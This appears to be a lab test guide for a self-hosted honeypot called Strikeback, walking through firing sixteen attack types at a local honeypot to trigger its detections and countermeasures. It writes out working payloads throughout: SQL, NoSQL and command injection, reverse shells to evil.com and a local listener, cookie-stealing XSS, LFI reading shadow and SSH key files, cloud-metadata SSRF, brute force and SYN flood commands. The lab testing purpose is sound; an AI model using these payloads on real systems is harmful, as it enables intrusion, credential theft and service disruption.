@@ -1,0 +1,798 @@
+================================================================================
+  STRIKEBACK — COMPLETE ATTACK & TEST GUIDE
+  YOUR KALI IP: 10.0.2.15 (VirtualBox NAT)
+  Dashboard:    http://127.0.0.1:3000
+  Honeypot:     http://10.0.2.15:8080
+================================================================================
+
+YOUR NETWORK SITUATION — READ THIS FIRST
+════════════════════════════════════════════════════════════════════════════════
+
+Your ip addr show output shows:
+  eth0: 10.0.2.15   ← VirtualBox NAT adapter
+  docker0: 172.17.0.1
+  br-dab13633f14e: 172.18.0.1
+
+PROBLEM: VirtualBox NAT (10.0.2.x) means your Kali is HIDDEN behind VirtualBox.
+A separate attacker machine on the LAN CANNOT directly reach 10.0.2.15.
+
+YOU HAVE 4 OPTIONS — pick the one that fits your setup:
+
+────────────────────────────────────────────────────────────────────────────────
+OPTION 1 — ATTACK FROM YOUR HOST MACHINE (Windows/Mac/Linux running VirtualBox)
+           EASIEST — no VirtualBox changes needed
+────────────────────────────────────────────────────────────────────────────────
+
+VirtualBox automatically creates port forwarding rules. Your host machine
+can reach Kali directly:
+
+From your HOST machine (Windows/Mac), attack these URLs:
+  http://127.0.0.1:8080    ← Honeypot website
+  http://localhost:8080    ← Same thing
+
+Dashboard (open in browser on HOST machine):
+  http://127.0.0.1:3000   ← Works from host via VirtualBox port forwarding
+
+BUT FIRST — you need to add port forwarding in VirtualBox:
+  1. In VirtualBox: click your Kali VM → Settings
+  2. Network → Adapter 1 → Advanced → Port Forwarding
+  3. Click the + icon and add these rules:
+
+     Name         Protocol   Host IP    Host Port   Guest IP      Guest Port
+     honeypot     TCP        127.0.0.1  8080        10.0.2.15     8080
+     dashboard    TCP        127.0.0.1  3000        10.0.2.15     3000
+     ssh-honey    TCP        127.0.0.1  2222        10.0.2.15     2222
+     api          TCP        127.0.0.1  8000        10.0.2.15     8000
+
+  4. Click OK — no restart needed
+  5. Now attack from your HOST machine:
+       http://127.0.0.1:8080   ← honeypot
+       http://127.0.0.1:3000   ← dashboard
+       ssh root@127.0.0.1 -p 2222   ← SSH honeypot
+
+Commands to run on HOST Windows (PowerShell or CMD):
+  curl http://127.0.0.1:8080/
+  curl "http://127.0.0.1:8080/search?q='+UNION+SELECT+1,2--"
+  curl "http://127.0.0.1:8080/.env"
+
+────────────────────────────────────────────────────────────────────────────────
+OPTION 2 — ADD HOST-ONLY ADAPTER (Best for two-VM lab setup)
+           Gives Kali a 192.168.56.x IP reachable from all VMs
+────────────────────────────────────────────────────────────────────────────────
+
+Do this once in VirtualBox:
+  1. VirtualBox menu → File → Tools → Network Manager
+  2. Create a Host-Only network if none exists (click + icon)
+     Default: vboxnet0 with IP 192.168.56.1
+  3. Click your Kali VM → Settings → Network → Adapter 2
+  4. Enable Network Adapter → Attached to: Host-only Adapter → vboxnet0
+  5. Click OK
+
+In Kali terminal:
+  sudo dhclient eth1         (get an IP on the new adapter)
+  ip addr show eth1          (see your new IP like 192.168.56.101)
+
+Run install.sh again:
+  sudo bash scripts/install.sh
+  (it will detect 192.168.56.101 and use that as DEFENDER_IP)
+
+Now your attacker VM also on vboxnet0 can reach:
+  http://192.168.56.101:8080   ← honeypot
+  http://192.168.56.101:3000   ← dashboard
+
+────────────────────────────────────────────────────────────────────────────────
+OPTION 3 — BRIDGED ADAPTER (Gets a real LAN IP like 192.168.1.x)
+           Best if you have a real attacker machine on your WiFi/LAN
+────────────────────────────────────────────────────────────────────────────────
+
+  1. VirtualBox → Kali Settings → Network → Adapter 1
+  2. Change "NAT" to "Bridged Adapter"
+  3. Select your real network adapter (WiFi or Ethernet)
+  4. Click OK, restart Kali networking:
+       sudo dhclient eth0
+       ip addr show eth0   (now shows 192.168.1.x)
+  5. Run install.sh again:
+       sudo bash scripts/install.sh
+
+Now ANY machine on your home/office WiFi can reach Kali at its real IP.
+
+────────────────────────────────────────────────────────────────────────────────
+OPTION 4 — ATTACK FROM KALI ITSELF (Simple local test — no second machine)
+────────────────────────────────────────────────────────────────────────────────
+
+Run all attack commands directly on your Kali machine.
+The honeypot is on 127.0.0.1:8080 — attacks from localhost still detected.
+Use the test script:
+  sudo bash scripts/test_attacks.sh
+
+OR manually from Kali terminal:
+  curl "http://127.0.0.1:8080/search?q='+UNION+SELECT+1,2--"
+  nmap -sS 127.0.0.1
+  ssh -p 2222 root@127.0.0.1
+
+IMPORTANT: Use X-Forwarded-For header to simulate a fake attacker IP:
+  curl "http://127.0.0.1:8080/search?q=test" -H "X-Forwarded-For: 192.168.1.100"
+
+================================================================================
+ YOUR CURRENT IP: 10.0.2.15
+ DEFENDER_IP in system: 10.0.2.15
+ Use OPTION 1 (port forwarding) for quickest results
+================================================================================
+
+================================================================================
+ ATTACK 1 — PORT SCANNING
+================================================================================
+
+What it detects: PORT_SCAN | medium severity
+
+From HOST machine (after port forwarding setup — OPTION 1):
+  nmap -sS 127.0.0.1
+  nmap -sS -sV -p 1-10000 -T4 127.0.0.1
+  nmap -sF 127.0.0.1      (FIN scan)
+  nmap -sN 127.0.0.1      (NULL scan)
+  nmap -sX 127.0.0.1      (XMAS scan)
+
+From Kali itself:
+  sudo nmap -sS 10.0.2.15
+
+After Host-Only setup (OPTION 2 — use your 192.168.56.x IP):
+  sudo nmap -sS 192.168.56.101
+  sudo nmap -sS -sV -sC -O -p 1-10000 -T4 192.168.56.101
+
+Dashboard shows: PORT_SCAN | medium
+
+================================================================================
+ ATTACK 2 — SQL INJECTION WITH BURP SUITE
+================================================================================
+
+What it detects: SQL_INJECTION | high severity
+
+BURP SUITE SETUP (on attacker / host machine):
+  Open Burp Suite
+  Proxy → Options → confirm listening on 127.0.0.1:8080
+  NOTE: if Burp is on 8080, change it to 8888 (conflicts with honeypot)
+  Set Firefox proxy: 127.0.0.1 port 8888
+
+  Open in Firefox (on host machine):  http://127.0.0.1:8080/login
+  Enter: username=admin  password=test  click Sign In
+  Burp intercepts the request
+
+MANUAL TEST IN BROWSER ADDRESS BAR (host machine):
+  http://127.0.0.1:8080/search?q='+UNION+SELECT+username,password+FROM+users--
+  http://127.0.0.1:8080/login?username=admin'+OR+1=1--&password=x
+  http://127.0.0.1:8080/search?q=1'+AND+SLEEP(5)--
+
+BURP REPEATER (change q= value each time, click Send):
+  1' UNION SELECT NULL--
+  1' UNION SELECT NULL,NULL--
+  1' UNION SELECT username,password FROM users--
+  admin'--
+  admin' OR 1=1--
+  ' OR '1'='1
+  1' AND 1=1--
+  1' AND SLEEP(5)--
+  admin'; DROP TABLE users;--
+
+BURP INTRUDER (automated):
+  Right-click request → Send to Intruder
+  Positions tab: highlight q= value → Add §
+  Payloads: Simple List, add:
+    '
+    ''
+    1'
+    ' OR 1=1--
+    ' UNION SELECT 1--
+    ' UNION SELECT 1,2--
+    1' AND SLEEP(5)--
+  Start Attack
+
+SQLMAP (terminal on host or Kali):
+  sqlmap -u "http://127.0.0.1:8080/search?q=test" --dbs --batch
+  sqlmap -u "http://127.0.0.1:8080/login" --data="username=admin&password=test" --dbs --batch
+
+Dashboard shows: SQL_INJECTION | high
+ATTACKER VIEW: expand row → see exact payload in red
+
+================================================================================
+ ATTACK 3 — BRUTE FORCE LOGIN
+================================================================================
+
+What it detects: BRUTE_FORCE | high (after 5 failures in 60 seconds)
+
+BURP INTRUDER (sniper mode on password):
+  Intercept POST /login in Burp → Send to Intruder
+  Positions: mark password value with §
+  Payloads: add these passwords:
+    admin, password, 123456, admin123, letmein, qwerty,
+    welcome, Password1, P@ssw0rd, root, toor, test123,
+    acmecorp, AcmeCorp123, Acm3C0rp, company2024
+  Start Attack
+
+BURP CLUSTER BOMB (user + password):
+  Mark both username AND password with §
+  Payload 1 — usernames: admin, root, jsmith, sjohnson, administrator
+  Payload 2 — passwords: admin, password, 123456, letmein, admin123
+
+HYDRA (from Kali terminal):
+  hydra -l admin -P /usr/share/wordlists/rockyou.txt \
+    -s 8080 127.0.0.1 \
+    http-post-form "/login:username=^USER^&password=^PASS^:Invalid" \
+    -t 10 -V
+
+  After Host-Only setup:
+  hydra -l admin -P /usr/share/wordlists/rockyou.txt \
+    -s 8080 192.168.56.101 \
+    http-post-form "/login:username=^USER^&password=^PASS^:Invalid" \
+    -t 10 -V
+
+MEDUSA (from Kali terminal):
+  medusa -h 127.0.0.1 -n 8080 -u admin \
+    -P /usr/share/wordlists/rockyou.txt \
+    -M http -m POST:/login:username=admin&password=PASS:Invalid -t 5
+
+ATTACKER VIEW: expand POST /login rows → see every password tried in red
+
+================================================================================
+ ATTACK 4 — SSH BRUTE FORCE + COWRIE HONEYPOT
+================================================================================
+
+What it detects: BRUTE_FORCE | high  +  SSH_COMMAND | medium per command
+
+MANUAL SSH (Cowrie accepts ANY password):
+  ssh -p 2222 root@127.0.0.1         (from Kali or host with port forwarding)
+  Type any password: password, 123456, letmein
+  You get a FAKE Linux shell
+
+COMMANDS TO TYPE INSIDE THE FAKE SHELL:
+  whoami
+  id
+  uname -a
+  hostname
+  cat /etc/passwd
+  cat /etc/shadow
+  ls -la /
+  ls -la /home
+  ls -la /root
+  ps aux
+  netstat -an
+  ifconfig
+  find / -name "*.conf" 2>/dev/null
+  find / -name "id_rsa" 2>/dev/null
+  wget http://evil.com/malware.sh -O /tmp/m.sh
+  curl http://evil.com/c2server -o /tmp/agent
+  python3 -c "import socket; s=socket.socket(); s.connect(('evil.com',4444))"
+  bash -i >& /dev/tcp/evil.com/4444 0>&1
+  sudo su
+  exit
+
+Each command = separate SSH_COMMAND event in dashboard
+
+HYDRA SSH BRUTE FORCE (from Kali terminal):
+  hydra -l root -P /usr/share/wordlists/rockyou.txt \
+    -t 4 -s 2222 127.0.0.1 ssh -V
+
+  After Host-Only setup:
+  hydra -l root -P /usr/share/wordlists/rockyou.txt \
+    -t 4 -s 2222 192.168.56.101 ssh -V
+
+================================================================================
+ ATTACK 5 — XSS
+================================================================================
+
+What it detects: XSS_ATTEMPT | medium severity
+
+IN BROWSER ADDRESS BAR (host machine or Kali):
+  http://127.0.0.1:8080/search?q=<script>alert('XSS')</script>
+  http://127.0.0.1:8080/search?q=<img src=x onerror=alert(1)>
+  http://127.0.0.1:8080/search?q=<svg onload=alert(1)>
+  http://127.0.0.1:8080/login?next=javascript:alert(document.cookie)
+
+COOKIE STEALING:
+  Start listener on Kali: nc -lvnp 8888
+  
+  In browser on host:
+  http://127.0.0.1:8080/search?q=<script>fetch('http://10.0.2.15:8888/?c='+document.cookie)</script>
+
+BURP INTRUDER XSS payloads (mark q= value):
+  <script>alert(1)</script>
+  <img src=x onerror=alert(1)>
+  <svg onload=alert(1)>
+  "><script>alert(1)</script>
+  '><img src=x onerror=alert(1)>
+  <ScRiPt>alert(1)</ScRiPt>
+  <details open ontoggle=alert(1)>
+  <video src=1 onerror=alert(1)>
+  <iframe onload=alert(1)>
+  javascript:alert(1)
+
+BEEFXSS (if installed):
+  beef-xss
+  In browser search box:
+  <script src="http://10.0.2.15:3000/hook.js"></script>
+
+================================================================================
+ ATTACK 6 — COMMAND INJECTION (AUTO-BLOCK FIRES)
+================================================================================
+
+What it detects: COMMAND_INJECTION | CRITICAL → auto-block in 0.3 seconds
+
+IN BROWSER ADDRESS BAR:
+  http://127.0.0.1:8080/search?q=test;id
+  http://127.0.0.1:8080/search?q=test|whoami
+  http://127.0.0.1:8080/search?q=test&&uname -a
+  http://127.0.0.1:8080/api/data?cmd=;cat /etc/passwd
+
+BURP REPEATER (intercept /search, change q= value):
+  test;id
+  test|id
+  test&&id
+  test||id
+  test`whoami`
+  $(id)
+  test;cat /etc/passwd
+  test;cat /etc/shadow
+  test;ls -la /
+  test;uname -a
+
+REVERSE SHELL ATTEMPT (from Kali terminal first start listener):
+  nc -lvnp 4444
+  
+  In Burp Repeater change q= to:
+  test;bash -i >& /dev/tcp/10.0.2.15/4444 0>&1
+
+AFTER AUTO-BLOCK FIRES — unblock to continue testing:
+  In Kali dashboard: click BLOCKED IPs tab → click UNBLOCK button
+  Or in Kali terminal:
+    sudo iptables -D INPUT -s ATTACKER_IP -j DROP
+    sudo iptables -D OUTPUT -d ATTACKER_IP -j DROP
+
+================================================================================
+ ATTACK 7 — LFI / PATH TRAVERSAL
+================================================================================
+
+What it detects: LFI_ATTEMPT | high severity
+
+IN BROWSER (host or Kali):
+  http://127.0.0.1:8080/search?file=../../../../etc/passwd
+  http://127.0.0.1:8080/search?file=../../../etc/shadow
+  http://127.0.0.1:8080/api/data?path=../../etc/passwd
+  http://127.0.0.1:8080/search?include=/proc/self/environ
+
+BURP REPEATER (add ?file= parameter):
+  ../../../../etc/passwd
+  ../../../../etc/shadow
+  ../../../../etc/hosts
+  ../../../../etc/crontab
+  ../../../../root/.ssh/id_rsa
+  ../../../../var/log/apache2/access.log
+  /proc/self/environ
+
+URL ENCODED (bypass filters):
+  ..%2F..%2F..%2Fetc%2Fpasswd
+  %2e%2e%2f%2e%2e%2fetc%2fpasswd
+  ..%252f..%252fetc%252fpasswd
+
+BURP INTRUDER with LFI wordlist:
+  Load: /usr/share/wordlists/seclists/Fuzzing/LFI/LFI-gracefulsecurity-linux.txt
+
+================================================================================
+ ATTACK 8 — SSRF
+================================================================================
+
+What it detects: SSRF_ATTEMPT | high severity
+
+IN BROWSER:
+  http://127.0.0.1:8080/api/data?url=http://169.254.169.254/latest/meta-data/
+  http://127.0.0.1:8080/search?url=http://127.0.0.1:5432/
+  http://127.0.0.1:8080/search?url=http://127.0.0.1:6379/
+
+BURP REPEATER (add ?url= parameter, try each):
+  http://169.254.169.254/latest/meta-data/
+  http://169.254.169.254/latest/meta-data/iam/security-credentials/
+  http://127.0.0.1:5432/
+  http://127.0.0.1:6379/
+  http://127.0.0.1:27017/
+  http://localhost:8000/api/metrics
+  http://0.0.0.0:8000/
+
+BYPASS FILTERS:
+  http://0x7f000001/
+  http://2130706433/
+  http://127.1/
+  http://[::ffff:127.0.0.1]/
+
+BURP COLLABORATOR (blind SSRF):
+  Burp menu → Burp Collaborator client → Copy URL
+  Set ?url=http://YOUR_COLLABORATOR_URL/
+  If server contacts Collaborator = SSRF confirmed
+
+================================================================================
+ ATTACK 9 — DIRECTORY BRUTE FORCE
+================================================================================
+
+What it detects: DIR_BRUTEFORCE | medium  /  SCANNER_DETECTED | medium
+
+MANUAL (browser or curl from Kali):
+  Visit each of these on host:
+  http://127.0.0.1:8080/.env          (gets fake secrets file)
+  http://127.0.0.1:8080/backup.sql    (gets fake DB dump)
+  http://127.0.0.1:8080/.git/config   (gets fake git config)
+  http://127.0.0.1:8080/robots.txt    (lists all hidden paths)
+  http://127.0.0.1:8080/admin/config  (gets all credentials)
+  http://127.0.0.1:8080/admin/users   (gets password hashes)
+
+GOBUSTER (Kali terminal):
+  gobuster dir -u http://127.0.0.1:8080 \
+    -w /usr/share/wordlists/dirb/common.txt -t 20
+
+  After Host-Only setup:
+  gobuster dir -u http://192.168.56.101:8080 \
+    -w /usr/share/wordlists/dirb/common.txt \
+    -x php,html,txt,sql,env,bak -t 20
+
+DIRB (Kali terminal):
+  dirb http://127.0.0.1:8080
+
+FEROXBUSTER (Kali terminal):
+  feroxbuster -u http://127.0.0.1:8080 \
+    -w /usr/share/wordlists/dirb/common.txt --depth 3 -t 20
+
+FFUF (Kali terminal):
+  ffuf -u http://127.0.0.1:8080/FUZZ \
+    -w /usr/share/wordlists/dirb/common.txt -mc 200,301,302,403
+
+BURP SPIDER:
+  Target tab → right-click http://127.0.0.1:8080 → Spider this host
+
+BURP ACTIVE SCAN:
+  Target tab → right-click → Actively scan → finds SQLi, XSS, LFI automatically
+
+================================================================================
+ ATTACK 10 — FULL SCANNERS
+================================================================================
+
+What it detects: SCANNER_DETECTED | medium
+
+NIKTO (Kali terminal):
+  nikto -h http://127.0.0.1:8080
+  nikto -h http://127.0.0.1:8080 -o /tmp/nikto.txt
+
+SQLMAP full:
+  sqlmap -u "http://127.0.0.1:8080/search?q=test" --dbs --tables --dump --batch --level=3
+
+METASPLOIT (Kali terminal):
+  msfconsole
+  use auxiliary/scanner/http/http_version
+  set RHOSTS 127.0.0.1
+  set RPORT 8080
+  run
+
+  use auxiliary/scanner/http/dir_scanner
+  set RHOSTS 127.0.0.1
+  set RPORT 8080
+  run
+
+OWASP ZAP (Kali GUI):
+  Open ZAP → Quick Start → http://127.0.0.1:8080 → Attack
+
+NUCLEI (Kali terminal):
+  nuclei -u http://127.0.0.1:8080 \
+    -t cves/ -t exposures/ -t misconfiguration/ \
+    -o /tmp/nuclei.txt
+
+SCANNER USER-AGENT DETECTION (instant — any machine):
+  curl http://127.0.0.1:8080/ -A "sqlmap/1.7"
+  curl http://127.0.0.1:8080/ -A "Nikto/2.1.6"
+  curl http://127.0.0.1:8080/ -A "gobuster/3.0"
+  curl http://127.0.0.1:8080/ -A "Metasploit/6.0"
+  curl http://127.0.0.1:8080/ -A "masscan/1.3"
+  curl http://127.0.0.1:8080/ -A "nuclei/2.9"
+
+================================================================================
+ ATTACK 11 — XXE
+================================================================================
+
+What it detects: XXE_ATTEMPT | high severity
+
+BURP REPEATER — POST to /api/data with XML body:
+  Content-Type: application/xml
+
+  Body (file read):
+  <?xml version="1.0" encoding="UTF-8"?>
+  <!DOCTYPE test [
+    <!ENTITY xxe SYSTEM "file:///etc/passwd">
+  ]>
+  <request><data>&xxe;</data></request>
+
+  Body (SSRF via XXE):
+  <?xml version="1.0"?>
+  <!DOCTYPE foo [
+    <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">
+  ]>
+  <request><data>&xxe;</data></request>
+
+BLIND XXE:
+  Start listener: nc -lvnp 8888
+  Body:
+  <?xml version="1.0"?>
+  <!DOCTYPE foo [
+    <!ENTITY % dtd SYSTEM "http://10.0.2.15:8888/evil.dtd">
+    %dtd;
+  ]>
+  <request><data>test</data></request>
+
+================================================================================
+ ATTACK 12 — NoSQL INJECTION
+================================================================================
+
+What it detects: NOSQL_INJECTION | high severity
+
+BURP REPEATER — POST /login with JSON:
+  Content-Type: application/json
+
+  {"username": {"$gt": ""}, "password": {"$ne": null}}
+  {"username": "admin", "password": {"$gt": ""}}
+  {"username": {"$regex": ".*"}, "password": {"$ne": ""}}
+  {"username": {"$in": ["admin","root","administrator"]}, "password": {"$gt": ""}}
+  {"username": {"$ne": "notexist"}, "password": {"$ne": "notexist"}}
+
+IN BROWSER URL:
+  http://127.0.0.1:8080/search?q[$gt]=&q[$lt]=z
+  http://127.0.0.1:8080/api/data?filter[$where]=function(){return true}
+
+================================================================================
+ ATTACK 13 — SSTI
+================================================================================
+
+What it detects: SSTI_ATTEMPT | high severity
+
+IN BROWSER SEARCH BOX (type directly):
+  {{7*7}}
+  ${7*7}
+  #{7*7}
+  {{7*'7'}}
+
+BURP REPEATER (change q= to each):
+  {{7*7}}
+  {{7*'7'}}
+  ${7*7}
+  #{7*7}
+  {{config}}
+  {{self}}
+  {{request}}
+  {{''.__class__.__mro__}}
+
+TPLMAP (Kali terminal):
+  git clone https://github.com/epinna/tplmap
+  cd tplmap
+  python3 tplmap.py -u "http://127.0.0.1:8080/search?q=*"
+
+================================================================================
+ ATTACK 14 — JWT ATTACK
+================================================================================
+
+What it detects: JWT_ATTACK | high severity
+
+BURP REPEATER — add header to any request:
+  Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJyb2xlIjoiYWRtaW4ifQ.
+
+BUILD YOUR OWN TOKEN (Kali Python):
+  python3
+  >>> import base64, json
+  >>> h = base64.urlsafe_b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).rstrip(b"=").decode()
+  >>> p = base64.urlsafe_b64encode(json.dumps({"role":"admin","user":"admin"}).encode()).rstrip(b"=").decode()
+  >>> print(h + "." + p + ".")
+
+JWT_TOOL (Kali terminal):
+  git clone https://github.com/ticarpi/jwt_tool
+  cd jwt_tool
+  python3 jwt_tool.py YOUR_TOKEN_HERE
+  python3 jwt_tool.py YOUR_TOKEN_HERE -X a   (alg:none attack)
+
+HASHCAT (crack weak secret):
+  hashcat -a 0 -m 16500 YOUR_JWT /usr/share/wordlists/rockyou.txt
+
+================================================================================
+ ATTACK 15 — SYN FLOOD (AUTO-BLOCK FIRES)
+================================================================================
+
+What it detects: SYN_FLOOD | CRITICAL → auto-block
+
+HPING3 (Kali terminal):
+  sudo hping3 -S --flood -p 8080 127.0.0.1
+  Press Ctrl+C after 5 seconds
+
+  With random source IPs:
+  sudo hping3 -S --flood --rand-source -p 8080 127.0.0.1
+
+  Timed (10 seconds):
+  timeout 10 sudo hping3 -S --flood -p 8080 127.0.0.1
+
+SCAPY (Kali Python):
+  python3
+  >>> from scapy.all import *
+  >>> send(IP(dst="10.0.2.15")/TCP(dport=8080,flags="S"), loop=1, inter=0.001)
+  (Press Ctrl+C after 5 seconds)
+
+================================================================================
+ ATTACK 16 — ARP SPOOFING
+================================================================================
+
+What it detects: ARP_SPOOFING | CRITICAL → auto-block
+
+NOTE: ARP spoofing works only on actual LAN (needs Host-Only or Bridged adapter)
+Not applicable with NAT — do OPTION 2 or 3 first.
+
+After Host-Only setup (OPTION 2):
+  sudo arpspoof -i eth1 -t 192.168.56.101 192.168.56.1
+  
+  OR with bettercap:
+  sudo bettercap
+  net.probe on
+  set arp.spoof.targets 192.168.56.101
+  arp.spoof on
+
+================================================================================
+ STRIKEBACK ACTIONS — EVERY BUTTON
+================================================================================
+
+HOW TO USE:
+  1. See attack appear in LIVE ATTACKS tab
+  2. Click the attacker IP → auto-fills Target IP box on the right
+  3. Click the action button
+  4. See result in STRIKEBACK LOG tab
+
+⛔ BLOCK
+  Runs: iptables -I INPUT -s IP -j DROP  (via nsenter on host)
+  Effect: All traffic from attacker silently dropped
+  Test: Ping Kali from attacker — no response
+
+🔒 ISOLATE
+  All 4 chains both directions blocked
+  Effect: Complete bidirectional lockout
+
+🕸 TARPIT
+  iptables REJECT --reject-with tcp-reset
+  Effect: Immediate TCP RST on every connection
+
+🐢 THROTTLE
+  tc qdisc htb rate 64kbit
+  Effect: Bandwidth capped at 64kbps (dialup speed)
+
+📉 RATE LIMIT
+  iptables hashlimit 10/sec
+  Effect: Max 10 TCP pkts/sec from attacker
+
+🕳 BLACKHOLE
+  ip route add blackhole IP/32
+  Effect: Kernel-level null route — fastest block possible
+
+↪ REDIRECT
+  iptables -t nat PREROUTING → :8080
+  Effect: All attacker TCP redirected to honeypot
+
+🍯 HONEYTRAP
+  Tags attacker in DB, serves fake canary data
+
+🎭 FAKE RESP
+  Generates unique canary token for tracking exfiltration
+
+🔍 SCAN BACK
+  nc -zv -w 1 IP PORT × 16 ports
+  Effect: See what services attacker is running
+
+✂ RESET CONN
+  ss -K dst IP
+  Effect: All live sessions terminated immediately
+
+🏷 TAG
+  Marks all events from this IP for analyst review
+
+📋 REPORT
+  Full threat report — count, types, score, first seen
+
+✅ UNBLOCK
+  Removes all iptables rules for this IP
+
+🌍 GEO BLOCK
+  ipset add geo_block IP + iptables DROP
+
+AUTO-STRIKEBACK (no button needed — fires automatically):
+  COMMAND_INJECTION → blocked in 0.3 seconds
+  SYN_FLOOD         → blocked in 0.3 seconds
+  DESERIALIZATION   → blocked in 0.3 seconds
+  ARP_SPOOFING      → blocked in 0.3 seconds
+
+================================================================================
+ DASHBOARD TABS EXPLAINED
+================================================================================
+
+⊞ SPLIT VIEW (button in header)
+  LEFT  = honeypot website as attacker sees it
+  RIGHT = live attack feed updating in real time
+
+🔴 LIVE ATTACKS
+  Every attack detected in real time
+  Click any IP → fills Target IP box
+  Click INSPECT → full detail modal with raw payload + complete history
+
+👁 ATTACKER VIEW
+  Click any row to expand — shows:
+  - PAGE BEING ATTACKED — full URL on honeypot
+  - WHAT ATTACKER SENT — decoded payload, POST body, cookies
+  - ATTACKER HEADERS — User-Agent yellow, Authorization red
+  - WHAT WE SERVED BACK — fake data description + HTTP status
+
+⚡ STRIKEBACK LOG
+  Every countermeasure with exact Linux command and result
+
+🚫 BLOCKED IPs
+  Active iptables DROP rules
+  Click UNBLOCK to remove (so you can keep testing)
+
+🧠 THREAT INTEL
+  Threat score per IP
+  low=1pt  medium=5pt  high=10pt  critical=25pt
+
+================================================================================
+ VERIFY DETECTIONS FROM KALI TERMINAL
+================================================================================
+
+All attacks (formatted):
+  curl http://127.0.0.1:8000/api/attacks | python3 -c "
+  import sys, json
+  for a in json.load(sys.stdin):
+      print(a['timestamp'][:19], a['src_ip'].ljust(15), a['attack_type'].ljust(25), a['severity'])
+  "
+
+Count by type:
+  curl http://127.0.0.1:8000/api/metrics | python3 -m json.tool
+
+Raw requests (what attacker sent):
+  curl http://127.0.0.1:8000/api/raw-log | python3 -m json.tool
+
+Blocked IPs:
+  curl http://127.0.0.1:8000/api/blocked-ips | python3 -m json.tool
+
+iptables rules:
+  sudo iptables -L INPUT -n --line-numbers
+
+Honeypot log live:
+  sudo docker exec sb-backend tail -f /var/log/honeypot/events.log
+
+All service logs:
+  sudo docker-compose logs -f backend
+
+================================================================================
+ TROUBLESHOOTING
+================================================================================
+
+Cannot reach http://127.0.0.1:8080 from host machine:
+  VirtualBox port forwarding not set up — see OPTION 1 above
+
+Dashboard shows Connecting...:
+  sudo docker-compose restart backend
+  Wait 20 seconds, press F5
+
+Attacks not appearing after sending:
+  Test: curl http://127.0.0.1:8080/
+  Check: sudo docker exec sb-backend tail -3 /var/log/honeypot/events.log
+  If empty: check port forwarding or use 127.0.0.1 directly from Kali
+
+Auto-block blocked you:
+  Click BLOCKED IPs tab → UNBLOCK button
+  Or: sudo iptables -D INPUT -s YOUR_IP -j DROP
+
+SSH connection refused:
+  ssh -p 2222 -o StrictHostKeyChecking=no root@127.0.0.1
+  Any password works
+
+Reset everything:
+  sudo docker-compose down -v && sudo docker-compose up --build -d
+
+After reboot:
+  cd strikeback-linux && sudo docker-compose up -d
+
+================================================================================
+ END
+================================================================================
